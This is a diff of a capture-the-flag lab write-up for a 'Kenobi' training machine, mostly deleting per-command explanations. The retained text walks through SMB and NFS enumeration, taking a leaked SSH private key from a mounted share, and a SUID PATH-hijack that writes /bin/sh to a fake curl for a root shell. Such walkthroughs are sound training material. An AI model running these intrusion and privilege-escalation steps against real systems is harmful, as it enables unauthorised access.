@@ -34,14 +34,6 @@ PORT      STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 17.22 seconds
 ```
 
-**Breakdown:**
-
-- `sudo` runs the scan with root privileges, which nmap needs for some scan types and for more accurate detection
-- `nmap` the port scanner
-- `-p-` scans all 65535 TCP ports, rather than nmap's default top 1000
-- `10.113.173.99` the target IP
-- `-T4` sets nmap's timing template to "aggressive," speeding the scan up at the cost of being more detectable
-
 This came back with 10 ports open, but the answer box only had space for a single digit, so a full port sweep wasn't the intended step here. Switching to nmap's default scan (its top 1000 ports) gave a cleaner result:
 
 ```shell
@@ -63,10 +55,6 @@ PORT     STATE SERVICE
 
 Nmap done: 1 IP address (1 host up) scanned in 1.25 seconds
 ```
-
-**Breakdown:**
-
-- `sudo nmap 10.113.173.99` same as above, with no extra flags, so nmap falls back to its default top-1000-port TCP scan
 
 This came back with fewer ports open, matching the single-digit answer field.
 
@@ -101,14 +89,6 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 12.35 seconds
 ```
 
-**Breakdown:**
-
-- `nmap` the port scanner
-- `-p139,445` restricts the scan to ports 139 and 445, the two SMB ports
-- `-sV` probes open ports to determine the service/version running on them
-- `-sC` runs nmap's default set of safe scripts against each detected service
-- `10.113.173.99` the target IP
-
 This confirmed Samba (version 4 of the daemon) on both SMB ports but gave no share listing.
 
 ### Question — Using the nmap command above, how many shares have been found?
@@ -130,14 +110,7 @@ PORT    STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 1.04 seconds
 ```
 
-**Breakdown:**
-
-- `nmap` the port scanner
-- `-p139,445` same port restriction as before
-- `--script=smb-enum-shares.nse,smb-enum-users.nse` loads two NSE scripts: one lists SMB shares, one lists SMB users
-- `10.113.173.99` the target IP
-
-Neither script produced any output — no share list and no user list. Fell back to `smbclient` to list shares directly instead:
+Neither script produced any output—no share list and no user list. Fell back to `smbclient` to list shares directly instead:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -154,13 +127,7 @@ Protocol negotiation to server 10.113.173.99 (for a protocol between LANMAN1 and
 Unable to connect with SMB1 -- no workgroup available
 ```
 
-**Breakdown:**
-
-- `smbclient` the SMB command-line client
-- `-L //10.113.173.99` lists the shares available on the host at that address, rather than connecting to one of them
-- `-N` suppresses the password prompt, authenticating as a null/anonymous session
-
-The listing showed the shares `print$`, `anonymous`, and `IPC$`. The SMB1 workgroup-listing attempt underneath failed, but that's just `smbclient` trying an older protocol to grab the workgroup name for display — it doesn't affect the share list above it.
+The listing showed the shares `print$`, `anonymous`, and `IPC$`. The SMB1 workgroup-listing attempt underneath failed, but that's just `smbclient` trying an older protocol to grab the workgroup name for display—it doesn't affect the share list above it.
 
 **Answer:** `—REDACTED—`
 
@@ -183,13 +150,6 @@ smb: \> get —REDACTED—
 getting file \—REDACTED— of size 12237 as —REDACTED— (57.2 KiloBytes/sec) (average 57.2 KiloBytes/sec)
 ```
 
-**Breakdown:**
-
-- `smbclient //10.113.173.99/anonymous` connects directly to the `anonymous` share, rather than just listing shares as `-L` did above
-- `-N` same as before, null/anonymous authentication
-- `ls`, run inside the `smbclient` shell, lists the contents of the current share directory
-- `get —REDACTED—`, also run inside the `smbclient` shell, downloads `—REDACTED—` from the share to the local working directory
-
 Tried `smbget` afterwards to grab the whole share recursively, as the task pointed to:
 
 ```shell
@@ -202,11 +162,11 @@ Downloaded 0b in 0 seconds
 
 **Breakdown:**
 
-- `smbget` another SMB download utility, separate from `smbclient`
+- `smbget` is another SMB download utility, separate from `smbclient`
 - `-R` recurses into subdirectories
 - `smb://10.113.173.99/anonymous` the share URL
 
-It reported downloading 0 bytes — no error, just nothing transferred — so this didn't pan out. The file was already in hand from `get` inside `smbclient`, so it didn't matter. Decided to just ignore all hand-holding from this room entirely from here on, given none of them worked so far. 
+It reported downloading 0 bytes—no error, just nothing transferred—so this didn't pan out. The file was already in hand from `get` inside `smbclient`, so it didn't matter. Decided to just ignore all hand-holding from this room entirely henceforth, given none of the commands the room gave worked so far anyways. 
 
 **Answer:** `—REDACTED—`
 
@@ -256,11 +216,7 @@ UseIPv6				off
 —SNIP—
 ```
 
-**Breakdown:**
-
-- `!cat —REDACTED—`, run inside the `smbclient` shell — the leading `!` passes the rest of the line to the local shell rather than treating it as an `smbclient` command, so this runs `cat` on the local copy of `—REDACTED—`
-
-The file turned out to hold two unrelated things: the output of generating an SSH key pair for the `kenobi` user, and a sample `proftpd.conf` showing the FTP port. This same number was already visible in the earlier full-port-range nmap scan, so it could have been read off that instead of needing the file.
+The file turned out to hold two unrelated things: the output of generating an SSH key pair for the `kenobi` user, and a sample `proftpd.conf` showing `Port 21`. This same number was already visible in the earlier nmap scan, so it could have been read off that instead of needing the file.
 
 **Answer:** `—REDACTED—`
 
@@ -349,13 +305,6 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 14.82 seconds
 ```
 
-**Breakdown:**
-
-- `sudo nmap 10.113.173.99` run with root privileges against the target
-- `-p21,22,80,111,139,445,2049` restricts the scan to the seven ports already known to be open, rather than rescanning the default top 1000
-- `-sV` service/version detection
-- `-sC` default safe script set
-
 This one scan answered several questions in this task at once, since it had already been run for other purposes earlier and just wasn't pasted at the time.
 
 ### Question — Lets get the version of ProFtpd. Use netcat to connect to the machine on the FTP port. What is the version?
@@ -373,21 +322,16 @@ Read straight off the scan above rather than connecting with netcat separately.
 ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
  Exploit Title                                                                                                                                                                                            |  Path
 ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
-ProFTPd —REDACTED— - 'mod_copy' Command Execution (Metasploit)                                                                                                                                                 | linux/remote/37262.rb
-ProFTPd —REDACTED— - 'mod_copy' Remote Command Execution                                                                                                                                                       | linux/remote/36803.py
-ProFTPd —REDACTED— - 'mod_copy' Remote Command Execution (2)                                                                                                                                                   | linux/remote/49908.py
-ProFTPd —REDACTED— - File Copy                                                                                                                                                                                 | linux/remote/36742.txt
+ProFTPd —REDACTED— - 'mod_copy' Command Execution (Metasploit)                                                                                                                                            | linux/remote/37262.rb
+ProFTPd —REDACTED— - 'mod_copy' Remote Command Execution                                                                                                                                                  | linux/remote/36803.py
+ProFTPd —REDACTED— - 'mod_copy' Remote Command Execution (2)                                                                                                                                              | linux/remote/49908.py
+ProFTPd —REDACTED— - File Copy                                                                                                                                                                            | linux/remote/36742.txt
 ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
 Shellcodes: No Results
 Papers: No Results
 ```
 
-**Breakdown:**
-
-- `searchsploit` searches a local copy of the Exploit-DB database for matching exploit titles
-- `proftpd —REDACTED—` the search terms — software name and version
-
-The results were all variations on the same `mod_copy` file-copy vulnerability.
+The results are all variations on the same `mod_copy` file-copy vulnerability.
 
 **Answer:** `—REDACTED—`
 
@@ -415,10 +359,7 @@ drwxrwxrwt 13 root  root  320 Nov 14 18:36 ..
 
 **Breakdown:**
 
-- `mkdir /tmp/kenobiNFS` creates an empty local directory to use as the mount point
-- `cd /tmp/kenobiNFS/` moves into that directory
 - `sudo mount 10.113.173.99:/var /tmp/kenobiNFS` mounts the remote NFS export `/var` from the target onto the local `/tmp/kenobiNFS` directory, with root privileges since mounting filesystems normally requires them
-- `ls -la` lists the mount point's contents, including hidden entries
 
 This came back empty, which didn't look right for a mounted share holding an entire `/var`. Backed out of the directory and back in to force a fresh listing:
 
@@ -451,13 +392,7 @@ drwxrwxrwt  8 root root         4096 Nov 14 18:24 tmp
 drwxr-xr-x  3 root root         4096 Sep  4  2019 www
 ```
 
-**Breakdown:**
-
-- `cd ..` moves up out of the mount point
-- `cd kenobiNFS` moves back into it
-- `ls -la` lists contents again
-
-This time the full contents of the target's `/var` showed up, `tmp` among them — the one that matters here.
+This time the full contents of the target's `/var` showed up.
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[/tmp/kenobiNFS]
@@ -478,14 +413,7 @@ systemd-private-0ca19a943f7644e88d8402141cf711ce-ModemManager.service-UfsR1e
 └─$ sudo chmod 600 id_rsa 
 ```
 
-**Breakdown:**
-
-- `cd tmp` moves into `/var/tmp` on the target, as seen through the mount
-- `ls` lists its contents
-- `cp id_rsa /tmp/` copies the key from the mounted share into the local `/tmp`, outside the mount
-- `sudo chmod 600 id_rsa` tightens the local copy's permissions to owner read/write only — `ssh` refuses to use a private key that's readable by anyone else
-
-`id_rsa` was already sitting in `/var/tmp` without having to run the `mod_copy` exploit from the task to put it there — whatever the lab's intended path, it turned up directly through the NFS mount.
+`id_rsa` sat inside `/var/tmp`. Used that to sign in as `kenobi`.
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[/tmp]
@@ -496,13 +424,6 @@ systemd-private-0ca19a943f7644e88d8402141cf711ce-ModemManager.service-UfsR1e
 kenobi@kenobi:~$ 
 ```
 
-**Breakdown:**
-
-- `ssh kenobi@10.113.173.99` connects over SSH as the `kenobi` user
-- `-i id_rsa` uses the copied private key for authentication instead of a password
-
-This landed a shell as `kenobi`.
-
 ### Question — What is Kenobi's user flag (/home/kenobi/user.txt)?
 
 ```shell
@@ -510,10 +431,6 @@ kenobi@kenobi:~$ cat /home/kenobi/user.txt
 
 —REDACTED—
 ```
-
-**Breakdown:**
-
-- `cat /home/kenobi/user.txt` prints the flag file's contents
 
 **Answer:** `—REDACTED—`
 
@@ -561,12 +478,10 @@ kenobi@kenobi:~$ find / -perm -04000 -ls 2>/dev/null
 
 **Breakdown:**
 
-- `find /` searches starting from the filesystem root
 - `-perm -04000` matches files that have the SUID bit set (the `4000` permission bit), regardless of their other permission bits
 - `-ls` prints each match in a detailed, `ls -l`-style listing instead of just the path
-- `2>/dev/null` redirects stderr to `/dev/null`, discarding the "Permission denied" noise from directories the current user can't read
 
-Most of this list is the usual suspects — `passwd`, `sudo`, `su`, `mount`, and a batch of `snap` core packages. Not being deeply familiar with what's "normal" on an Ubuntu system made it hard to be certain, but `—REDACTED—` stood out against the rest, since every other entry is a well-known system binary and this one isn't.
+Most of this list is the usual suspects—`passwd`, `sudo`, `su`, `mount`, and a batch of `snap` core packages. Not being deeply familiar with what's "normal" on an Ubuntu system at this point, it took me some time to identify `—REDACTED—` as being out of the ordinary.
 
 **Answer:** `—REDACTED—`
 
@@ -582,11 +497,7 @@ kenobi@kenobi:~$ —REDACTED—
 ** Enter your choice :^C
 ```
 
-**Breakdown:**
-
-- `—REDACTED—` runs the binary by its full path
-
-The menu listed status check, kernel version, and ifconfig. Cancelled out of the prompt rather than picking one yet.
+The menu offers status check, kernel version, and ifconfig. Cancelled out of the prompt rather than picking one yet.
 
 **Answer:** `—REDACTED—`
 
@@ -627,9 +538,8 @@ ifconfig
 **Breakdown:**
 
 - `strings` scans a binary file for sequences of printable characters, a quick way to see hardcoded text without disassembling it
-- `—REDACTED—` the file to scan
 
-Each menu option maps to a shell command baked into the binary: `curl -I localhost`, `uname -r`, and `ifconfig`. None of them are called by their full path (`/usr/bin/curl`, `/usr/bin/uname`, `/usr/bin/ifconfig`), which means the binary relies on the `PATH` environment variable to find them at runtime. Combined with the `setuid` string also present — meaning the program calls `setuid()` to run as the file's owner (root, per its permissions) rather than the invoking user — this gave a way in: if a fake `curl` could be placed somewhere earlier in `PATH` than the real one, the menu would run that instead, as root.
+Each menu option maps to a shell command baked into the binary: `curl -I localhost`, `uname -r`, and `ifconfig`. None of them are called by their full path (`/usr/bin/curl`, `/usr/bin/uname`, `/usr/bin/ifconfig`), which means the binary relies on the `PATH` environment variable to find them at runtime. Combined with the `setuid` string also present—meaning the program calls `setuid()` to run as the file's owner (root, per its permissions) rather than the invoking user—this gave a way in: if a fake `curl` could be placed somewhere earlier in `PATH` than the real one, the menu would run that instead, as root.
 
 ### Question — What is the root flag (/root/root.txt)?
 
@@ -680,13 +590,9 @@ kenobi@kenobi:~$ find / -writable -type d 2>/dev/null
 ```
 
 **Breakdown:**
-
-- `find /` searches from the filesystem root
 - `-writable` matches only entries the current user can write to
-- `-type d` restricts matches to directories
-- `2>/dev/null` discards permission-denied noise, as before
 
-Plenty of options came back, but plain old `/tmp` is the obvious choice — world-writable and already on the default `PATH`.
+Plenty of options came back. Decided to choose `/tmp`.
 
 ```shell
 kenobi@kenobi:~$ export PATH=/tmp:$PATH
@@ -709,14 +615,6 @@ kenobi@kenobi:~$ cat /tmp/curl
 kenobi@kenobi:~$ chmod 777 /tmp/curl
 ```
 
-**Breakdown:**
-
-- `echo /bin/sh > /tmp/curl` writes the text `/bin/sh` into a new file at `/tmp/curl`, creating a fake `curl` that's really just a script that launches a shell
-- `cat /tmp/curl` confirms the file's contents
-- `chmod 777 /tmp/curl` makes the fake binary readable, writable and executable by everyone, since `—REDACTED—` will need to execute it
-
-Given the whole point of this task was demonstrating path manipulation, there wasn't much doubt this would work, but it was worth confirming anyway.
-
 ```shell
 kenobi@kenobi:~$ —REDACTED—
 
@@ -730,22 +628,12 @@ kenobi@kenobi:~$ —REDACTED—
 root
 ```
 
-**Breakdown:**
-
-- `—REDACTED—` runs the SUID binary again, now with the manipulated `PATH` in place
-- `1` selects "status check," which the earlier `strings` output showed runs `curl -I localhost` with no full path, so it picks up the fake `curl` in `/tmp` first
-- `whoami`, run inside the shell that popped, confirms the effective user
-
-The fake `curl` launched `/bin/sh` in its place, and because `—REDACTED—` runs with `setuid` as root, that shell came up as root too.
+The fake `curl` launched `/bin/sh` in its place, and because `—REDACTED—` runs with `setuid` as root, that shell came up as root.
 
 ```shell
 # cat /root/root.txt
 
 —REDACTED—
 ```
-
-**Breakdown:**
-
-- `cat /root/root.txt` prints the root flag file
 
 **Answer:** `—REDACTED—`
